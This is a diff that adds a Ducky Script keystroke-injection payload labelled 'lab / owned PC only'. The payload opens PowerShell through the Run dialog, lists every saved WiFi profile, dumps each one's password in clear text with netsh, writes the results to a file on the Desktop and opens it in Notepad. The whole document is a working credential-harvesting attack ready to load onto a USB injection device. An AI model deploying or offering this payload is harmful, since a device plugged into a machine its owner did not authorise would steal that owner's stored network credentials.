@@ -1,0 +1,11 @@
+REM Name: WiFi password dump (lab / owned PC only)
+REM Description: Lists saved WiFi profiles with keys in PowerShell and opens the result
+DELAY 1000
+GUI r
+DELAY 700
+STRING powershell
+ENTER
+DELAY 1500
+DEFAULT_DELAY 15
+STRING (netsh wlan show profiles) | Select-String 'All User Profile' | % { $n=($_.ToString().Split(':')[1]).Trim(); netsh wlan show profile name=$n key=clear } | Out-File "$env:USERPROFILE\Desktop\wifi_passwords.txt"; notepad "$env:USERPROFILE\Desktop\wifi_passwords.txt"
+ENTER
